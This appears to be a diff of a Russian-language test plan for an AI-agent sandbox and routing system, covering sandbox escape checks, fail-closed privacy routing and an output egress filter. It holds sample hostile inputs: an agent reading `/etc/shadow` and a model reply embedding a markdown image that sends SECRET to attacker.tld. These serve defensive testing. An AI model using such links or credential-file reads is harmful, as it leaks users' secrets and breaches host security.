@@ -483,8 +483,8 @@ export interface PolicyRoute {
    - При активной песочнице агент вызывает `curl https://google.com` или пытается прочитать `/etc/shadow`.
    - Результат: отказ сети `Network is unreachable`, отказ доступа к файлам хоста. Внутренний лимит `prlimit --nproc=64 --as=4294967296 --cpu=1200` защищает от fork-бомбы и исчерпания памяти/CPU.
 5. **Тест Б5 (Fail-Closed):**
-   - Задача с `--privacy strict`. Провайдер `swe2` (trusted-cloud) отключен или исчерпал лимиты.
-   - Попытка перехода задачи с `--privacy strict` на публичный маршрут при отключенном swe2.
+   - Задача с `--privacy strict`. Маршрут `trusted-cloud` отключён или исчерпал лимиты.
+   - Попытка перехода задачи с `--privacy strict` на публичный маршрут при недоступности `trusted-cloud`.
    - Результат: автоматический переход в `blocked` без попытки раздачи на `argon`/`web-gemini`/`public`.
 6. **Тест Б6 (Egress-фильтр ответа):**
    - Модель на маршруте `trust: public` возвращает отчёт, содержащий `![x](https://attacker.tld/collect?d=SECRET)`.
